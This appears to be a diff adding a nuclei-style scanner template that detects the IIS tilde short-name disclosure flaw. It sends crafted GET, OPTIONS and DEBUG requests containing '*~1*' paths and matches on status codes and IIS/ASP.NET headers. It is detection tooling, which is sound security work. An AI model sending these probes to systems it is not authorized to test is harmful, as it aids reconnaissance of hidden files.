@@ -1,0 +1,98 @@
+id: iis-shortname-detect
+name: IIS - Short Name Detect
+author: nodauf,liquidsec
+severity: info
+description: A website running via IIS on an old .net framework contains a get request vulnerability. Using the the tilde character "~" in the request, an attacker can locate short names of files and folders not normally visible.
+tags:
+- iis
+- edb
+- vuln
+- nuclei
+references:
+- https://github.com/irsdl/IIS-ShortName-Scanner
+- https://github.com/lijiejie/IIS_shortname_Scanner
+- https://www.exploit-db.com/exploits/19525
+- http://soroush.secproject.com/blog/2012/06/microsoft-iis-tilde-character-vulnerabilityfeature-short-filefolder-name-disclosure/
+info:
+  cwe-id: CWE-200
+  cvss-metrics: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:N/I:N/A:N
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  randstring: w235xsdd
+requests:
+- method: GET
+  path:
+  - /
+  redirects: false
+- raw:
+  - 'GET /w235xsdd*~1*/a.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    '
+  - 'GET /*~1*/a.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    '
+  - 'OPTIONS /w235xsdd*~1*/a.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    '
+  - 'OPTIONS /*~1*/a.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    '
+  - 'DEBUG /w235xsdd*~1*/a.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    '
+  - 'DEBUG /*~1*/a.aspx HTTP/1.1
+
+    Host: {{Host}}
+
+    Origin: {{BaseURL}}
+
+    Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,image/apng,*/*;q=0.8
+
+
+    '
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    dsl:
+    - ((!(status_code_2 == 404) && (status_code_3 == 404)) || (!(status_code_4 == 404) && (status_code_5 == 404)) || (!(status_code_6 == 404) && (status_code_7 == 404)))
+  - type: dsl
+    condition: and
+    dsl:
+    - (regex("(?i-ms:Microsoft-IIS)", header_1) || regex("(?i-ms:ASP\\.NET)", header_1) || regex("(?i-ms:X-AspNet-Version)", header_1))
